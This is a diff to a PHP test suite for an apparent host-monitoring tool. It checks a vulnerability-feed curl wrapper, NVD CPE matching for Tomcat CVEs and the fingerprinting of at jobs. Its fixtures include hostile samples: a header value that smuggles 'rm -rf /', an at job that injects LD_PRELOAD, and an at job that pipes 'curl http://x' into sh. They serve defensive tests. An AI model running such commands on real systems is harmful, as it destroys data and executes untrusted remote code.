@@ -23740,6 +23740,9 @@ function testWatchmanVuln(): void
     $host = strtolower(trim(php_uname('n')));
     check('vuln curl: no version, no host name, no id in what goes out', !str_contains($line, AGENT_VERSION) && ($host === '' || !str_contains(strtolower($line), $host))
         && !preg_match('/X-Office|regGUID|Cookie/i', $line));
+    // review 2026-12-06: root's ~/.curlrc (-k, a proxy, a token) never applies — `-q` must be curl's first argument
+    same('vuln curl: root\'s .curlrc never read (-q first) — the lists\' and the advisories\' fetches', [['curl', '-q'], ['curl', '-q']],
+        [array_slice($args, 0, 2), array_slice(watchmanVulnGhsaCurl('https://api.github.com/repos/a/b/security-advisories', null), 0, 2)]);
     same('vuln curl: a Since that isn\'t a date — left out; an address that isn\'t https — refused', [false, 'bad_url'],
         [in_array('If-Modified-Since: x"; rm -rf /', watchmanVulnCurl('https://example.org/', 1, 'x"; rm -rf /'), true), watchmanVulnGet('http://example.org/x', 1, null)['err']]);
     same('vuln curl: its answer — body, code, Last-Modified; a failure', [[200, '{"a":1}', 'Fri, 20 Nov 2026 17:48:39 GMT', null], [0, '', null]],
@@ -24595,6 +24598,12 @@ function testWatchmanVulnHome(): void
     $tomcat = fn (string $sw = '*') => ['vulnerable' => true, 'criteria' => "cpe:2.3:a:apache:tomcat:*:*:*:*:*:$sw:*:*", 'versionStartIncluding' => '9.0.0', 'versionEndIncluding' => '9.0.17'];
     $on = fn (string $os) => ['operator' => 'AND', 'nodes' => [['operator' => 'OR', 'negate' => false, 'cpeMatch' => [$tomcat()]],
         ['operator' => 'OR', 'negate' => false, 'cpeMatch' => [['vulnerable' => false, 'criteria' => "cpe:2.3:o:$os:-:*:*:*:*:*:*:*"]]]]];
+    $tcAt = fn (array $conf, string $have) => watchmanVulnVerdict(watchmanVulnNvdReduce(['vulnerabilities' => [['cve' => ['id' => 'CVE-2020-5741', 'configurations' => [$conf]]]]],
+        'CVE-2020-5741'), WATCH_VULN_PRODUCTS['tomcat']['cna'], $have);
+    $winEnd = ['operator' => 'AND', 'nodes' => [['operator' => 'OR', 'negate' => false, 'cpeMatch' => [['vulnerable' => true, 'criteria' => 'cpe:2.3:a:apache:tomcat:*:*:*:*:*:*:*:*',
+        'versionEndExcluding' => '9.0.18']]], ['operator' => 'OR', 'negate' => false, 'cpeMatch' => [['vulnerable' => false, 'criteria' => 'cpe:2.3:o:microsoft:windows:-:*:*:*:*:*:*:*']]]]];
+    same('vuln nvd platform: Windows only, an exclusive end — past it not affected (fixed from it), inside it can\'t be said', [['no', '9.0.18'], 'maybe'],
+        [$tcAt($winEnd, '9.0.20'), $tcAt($winEnd, '9.0.10')[0]]);
     same('vuln nvd platform: AND Windows, a target_sw Windows — maybe; AND Linux, AND Debian, no platform, target_sw node.js — affected',
         ['maybe', 'maybe', 'yes', 'yes', 'yes', 'yes'],
         [$tc($on('microsoft:windows')), $tc(['nodes' => [['operator' => 'OR', 'negate' => false, 'cpeMatch' => [$tomcat('windows')]]]]), $tc($on('linux:linux_kernel')),
@@ -26673,7 +26682,7 @@ function testWatchmanRules6a(): void
     // the at job's look: the fingerprint only for one clean command
     $tmp = hardeningTmp('watch-6a');
     @mkdir("$tmp/atjobs", 0700, true);
-    $head = "#!/bin/sh\n# atrun uid=0 gid=0\n# mail root 0\numask 22\nPATH=/usr/bin:/bin; export PATH\ncd / || {\n\t echo 'x' >&2\n\t exit 1\n}\n";
+    $head = "#!/bin/sh\n# atrun uid=0 gid=0\n# mail root 0\numask 22\nPATH=/usr/bin:/bin; export PATH\ncd / || {\n\t echo 'Execution directory inaccessible' >&2\n\t exit 1\n}\n";      // at's own words (2026-12-06: the head must be exactly at's)
     file_put_contents("$tmp/atjobs/a0000101c2b3a4", $head . "/usr/local/bin/tidy --all\n");
     file_put_contents("$tmp/atjobs/a0000201c2b3b0", str_replace("umask 22\n", "umask 22\nLD_PRELOAD=/tmp/x.so; export LD_PRELOAD\n", $head) . "/usr/local/bin/tidy --all\n");
     file_put_contents("$tmp/atjobs/a0000301c2b3c0", $head . "/usr/local/bin/tidy --all\ncurl http://x | sh\n");
